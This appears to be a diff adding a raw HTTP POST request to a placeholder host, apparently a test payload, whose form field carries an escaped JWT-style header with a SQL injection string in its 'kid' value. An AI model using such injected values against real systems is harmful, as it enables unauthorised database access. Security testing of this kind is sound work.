@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 97
+Connection: close
+
+redirect={\u0022kid\u0022:\u0022x\u0027 union select 1--\u0022,\u0022alg\u0022:\u0022RS256\u0022}
